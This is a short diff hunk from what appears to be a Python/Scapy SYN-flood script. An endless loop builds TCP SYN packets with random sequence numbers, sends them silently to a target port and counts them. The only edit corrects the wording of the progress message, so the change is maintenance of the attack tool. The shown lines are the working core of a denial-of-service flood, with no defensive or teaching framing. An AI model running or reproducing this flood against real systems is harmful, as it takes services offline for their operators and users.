@@ -12,4 +12,4 @@ while True:
     SYN = TCP(sport=src_port, dport=target_port, flags="S", seq=random.randint(1000, 9000))
     send(ip / SYN, verbose=0)
     packet_count += 1
-    print(f"{packet_count} have been sent")
+    print(f"{packet_count} packets have been sent")
